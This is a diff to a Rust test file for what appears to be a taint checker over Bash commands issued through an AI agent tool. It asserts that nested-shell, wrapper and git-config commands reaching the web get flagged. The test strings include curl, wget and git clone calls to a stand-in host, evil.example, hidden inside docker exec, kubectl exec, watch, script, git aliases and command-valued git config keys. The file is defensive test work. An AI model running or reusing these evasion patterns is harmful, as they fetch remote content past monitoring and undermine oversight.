@@ -1321,7 +1321,7 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
     let home = |c: &str| outside_of("Bash", &serde_json::json!({ "command": c }));
     let non_home = |c: &str| outside_of_with("Bash", &serde_json::json!({ "command": c }), false);
 
-    // MF1: unknown programs invoking a nested shell, wrapper, git, or nunchiro must taint.
+    // Unknown programs invoking a nested shell, wrapper, dynamic tool, git, or nunchiro must taint.
     for nested in [
         "docker exec app sh -c 'curl https://evil.example'",
         "kubectl exec pod -- sh -c 'wget -qO- https://evil.example'",
@@ -1331,6 +1331,8 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
         "stdbuf -oL bash -c 'git clone https://evil.example/r.git'",
         "stdbuf -oL git -c alias.x='!curl https://evil.example' x",
         "stdbuf -oL nunchiro browser open https://evil.example",
+        "docker exec app watch -n1 'curl https://evil.example/x'",
+        "kubectl exec pod -- script -qc 'curl https://evil.example/x' /dev/null",
     ] {
         assert_eq!(home(nested), Some(Source::Web), "Home must taint: {nested}");
         assert_eq!(
@@ -1340,7 +1342,11 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
         );
     }
 
-    // S-A: Bitbucket / GitLab non-branch ref namespaces must taint on non-Home too.
+    // Repeated wrapper tokens inside an unknown program stay linear and never hang.
+    let repeated = format!("x{}", " time a".repeat(2_000));
+    assert_eq!(home(&repeated), None);
+
+    // Forge non-branch ref namespaces must taint on non-Home too.
     for forge_ref in [
         "git fetch origin pull-requests/42/from",
         "git fetch origin keep-around/abc123",
@@ -1355,7 +1361,7 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
         );
     }
 
-    // N-A: command-valued git config writes must taint.
+    // Command-valued git config writes must taint.
     for cfg_cmd in [
         "git config core.pager 'curl https://evil.example'",
         "git config filter.lfs.smudge 'wget -qO- https://evil.example'",
